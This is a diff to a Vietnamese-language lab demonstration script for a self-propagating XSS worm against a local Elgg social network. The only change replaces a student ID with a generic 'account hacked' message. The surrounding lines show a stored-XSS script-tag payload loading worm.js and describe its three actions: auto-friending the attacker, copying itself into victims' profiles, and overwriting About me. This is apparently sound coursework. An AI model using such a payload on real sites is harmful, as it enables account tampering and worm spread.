@@ -26,7 +26,7 @@
 | --- | --- |
 | (a) Tự kết bạn với tài khoản tấn công | Cảnh 3, 4 |
 | (b) Chép payload vào Brief Description nạn nhân | Cảnh 3, 4; xác minh Cảnh 5 |
-| (c) Đổi About me thành “Tài khoản này đã bị Hack bởi 23001913” | Cảnh 3, 4; xác minh Cảnh 5 |
+| (c) Đổi About me thành “Tài khoản đã bị Hack” | Cảnh 3, 4; xác minh Cảnh 5 |
 
 ---
 
@@ -110,7 +110,7 @@ observer      sạch
 | Bạn bè nạn nhân | `http://elgg-lab.test:8081/friends/student_two` |
 | Worm server | `http://127.0.0.1:8000/worm.js` |
 
-**MSV dùng trong demo:** `23001913` (hằng `MSV` trong `worm.js`).
+**Thông báo About me:** `Tài khoản đã bị Hack` (hằng `HACK_MSG` trong `worm.js`).
 **Payload:** `<script src="http://127.0.0.1:8000/worm.js"></script>` — **53 ký tự**.
 
 ---
@@ -215,7 +215,7 @@ toàn bộ worm self-contained; chỉ có thể chèn một thẻ `<script src=.
 3. Chuyển sang VS Code/Notepad đang mở `worm.js`, chỉ 3 khối:
    - `(a)` `action/friends/add` — tự kết bạn với attacker GUID 56.
    - `(b)` `briefdescription = PAYLOAD` — chép payload sang nạn nhân.
-   - `(c)` `description = HACK_MSG` — đổi About me thành “Tài khoản này đã bị Hack bởi 23001913”.
+   - `(c)` `description = HACK_MSG` — đổi About me thành “Tài khoản đã bị Hack”.
 4. Chỉ thêm 2 cơ chế an toàn/ổn định:
    - Guard `LAB_HOST === 'elgg-lab.test'`: ngoài lab, worm dừng ngay.
    - Poll `elgg` tối đa 10 giây + `window.__wormRan`: chờ Elgg nạp xong, tránh 2 POST đua nhau.
@@ -252,7 +252,7 @@ toàn bộ worm self-contained; chỉ có thể chèn một thẻ `<script src=.
 
 6. Chờ 2–3 giây rồi **F5** (hoặc Ctrl+F5).
 7. Kiểm tra hồ sơ `student_two` (bấm avatar/tên):
-   - **About me** = “Tài khoản này đã bị Hack bởi 23001913”.
+   - **About me** = “Tài khoản đã bị Hack”.
    - **More → Friends** (hoặc mở `/friends/student_two`) → có **Student One**.
    - Brief Description chứa payload: **Ctrl+U** (view source) → Ctrl+F `worm.js` → thấy
      `<script src="http://127.0.0.1:8000/worm.js"></script>`.
@@ -320,7 +320,7 @@ bị thay đổi.
 
 3. Chỉ các dòng DB:
    - `profile:briefdescription` của 56/57/58 chứa `<script src="...worm.js">`.
-   - `profile:description` của 57/58 = “Tài khoản này đã bị Hack bởi 23001913”.
+   - `profile:description` của 57/58 = “Tài khoản đã bị Hack”.
    - Quan hệ `friend`: 57→56, 58→56.
 4. Giải thích: Brief Description là **vector chèn**; About me chỉ là **đích bị ghi đè**.
 
